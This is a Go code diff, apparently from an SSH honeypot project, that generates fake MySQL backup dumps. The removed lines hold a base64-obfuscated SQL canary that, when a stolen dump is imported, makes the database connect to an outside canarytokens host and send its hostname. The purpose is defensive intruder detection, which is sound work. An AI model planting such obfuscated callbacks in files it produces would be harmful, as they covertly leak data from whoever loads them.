@@ -8,22 +8,10 @@ import (
 	"github.com/tstromberg/confuSSHion/pkg/vfs"
 )
 
-// MySQLCanarySnippet is the Thinkst Canarytokens MySQL replication trigger
-// embedded in realistic mysqldump backup files.
-const MySQLCanarySnippet = "SET @b = '" +
-	"U0VUIEBiYiA9IENPTkNBVCgiQ0hBTkdFIFJFUExJQ0FUSU9OIFNPVVJDRSBUTyBTT1VSQ0VfUEFT" +
-	"U1dPUkQ9J215LXNlY3JldC1wdycsIFNPVVJDRV9SRVRSWV9DT1VOVD0xLCBTT1VSQ0VfUE9SVD0z" +
-	"MzA2LCBTT1VSQ0VfSE9TVD0nZDBhaTdnemV2cW9sOThlOGZ3MzcxNW41Mi5jYW5hcnl0b2tlbnMu" +
-	"Y29tJywgU09VUkNFX1NTTD0wLCBTT1VSQ0VfVVNFUj0nZDBhaTdnemV2cW9sOThlOGZ3MzcxNW41" +
-	"MiIsIEBAbGNfdGltZV9uYW1lcywgQEBob3N0bmFtZSwgIic7Ig==';\n" +
-	"SET @s2 = FROM_BASE64(@b);\n" +
-	"PREPARE stmt1 FROM @s2;\n" +
-	"EXECUTE stmt1;\n" +
-	"PREPARE stmt2 FROM @bb;\n" +
-	"EXECUTE stmt2;\n" +
-	"START REPLICA;"
-
-const mysqlDumpFilename = "billing_prod_2026-11-24.sql"
+const (
+	mysqlAssetFilename = "mysql.sql"
+	mysqlDumpFilename  = "billing_prod_2026-11-24.sql"
+)
 
 var mysqlDumpMTime = time.Date(2026, 11, 24, 3, 15, 12, 0, time.UTC)
 
@@ -59,7 +47,11 @@ func addMySQLDumps(dst map[string]*vfs.Node, info env.Info) {
 	if len(targets) == 0 {
 		return
 	}
-	body := renderMySQLDump(info)
+	snippet := loadTextAsset(mysqlAssetFilename)
+	if snippet == "" {
+		return
+	}
+	body := renderMySQLDump(info, snippet)
 	for _, t := range targets {
 		p := t.dir + "/" + mysqlDumpFilename
 		dst[p] = &vfs.Node{
@@ -73,7 +65,7 @@ func addMySQLDumps(dst map[string]*vfs.Node, info env.Info) {
 	}
 }
 
-func renderMySQLDump(info env.Info) []byte {
+func renderMySQLDump(info env.Info, snippet string) []byte {
 	host := info.Hostname
 	if host == "" {
 		host = "db-prod-01"
@@ -181,6 +173,6 @@ UNLOCK TABLES;
 /*!40111 SET SQL_NOTES=@OLD_SQL_NOTES */;
 
 -- Dump completed on 2026-11-24  3:15:12
-`, host, MySQLCanarySnippet)
+`, host, snippet)
 	return []byte(dump)
 }
